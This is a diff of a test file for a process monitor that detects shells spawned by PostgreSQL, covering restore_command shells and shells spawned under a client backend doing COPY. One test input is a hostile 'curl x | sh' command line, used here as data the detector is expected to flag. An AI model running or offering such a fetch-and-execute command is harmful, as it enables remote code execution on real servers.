@@ -207,9 +207,36 @@ describe('a restore_command shell that already exited (blank cmdline)', () => {
   });
 
   it('is still reported when it is alive, has a command line, or is not a direct child', () => {
-    expect(poll(RECOVERY, '', 'S')).toHaveLength(1);
     expect(poll(RECOVERY, 'sh -c curl x | sh', null)).toHaveLength(1);
     expect(poll(RECOVERY, '', null, { 602: [600, 'helper', 'helper'] }, 602)).toHaveLength(1);
+  });
+
+  it('holds a live blank restore shell back and re-reads its command line (exec race, wiley 12-26)', () => {
+    const RESTORE = 'sh -c bun /app/replica.ts wal 000000010000047E00000048 pg_wal/RECOVERYXLOG';
+    const tree: Tree = { 510: [1, 'postgres', 'postgres -D /data/pg'], 600: [510, 'postgres', RECOVERY], 601: [600, 'sh', ''] };
+    const { fs } = fakeProc(tree);
+    const w = new PostgresShellWatch({ bus: { publish: () => {} }, settings: { ...postgresShellSettings(), enabled: true }, log: () => {}, procfs: fs });
+    expect(w.poll()).toHaveLength(0);
+    tree[601][2] = RESTORE; // the loader has filled in argv now
+    expect(w.poll()).toHaveLength(0);
+    expect(w.poll()).toHaveLength(0);
+  });
+
+  it('reports a live restore shell that stays blank', () => {
+    const tree: Tree = { 510: [1, 'postgres', 'postgres -D /data/pg'], 600: [510, 'postgres', RECOVERY], 601: [600, 'sh', ''] };
+    const { fs } = fakeProc(tree);
+    const w = new PostgresShellWatch({ bus: { publish: () => {} }, settings: { ...postgresShellSettings(), enabled: true }, log: () => {}, procfs: fs });
+    expect(w.poll()).toHaveLength(0);
+    expect(w.poll()).toHaveLength(0);
+    expect(w.poll()).toHaveLength(1);
+    expect(w.poll()).toHaveLength(0);
+  });
+
+  it('holds nothing back under a client backend', () => {
+    const tree: Tree = { 510: [1, 'postgres', 'postgres -D /data/pg'], 600: [510, 'postgres', 'postgres: supabase_admin postgres 45.1.2.3(5544) COPY'], 601: [600, 'sh', ''] };
+    const { fs } = fakeProc(tree);
+    const w = new PostgresShellWatch({ bus: { publish: () => {} }, settings: { ...postgresShellSettings(), enabled: true }, log: () => {}, procfs: fs });
+    expect(w.poll()).toHaveLength(1);
   });
 
   it('knows the recovery title and nothing that only starts like it', () => {
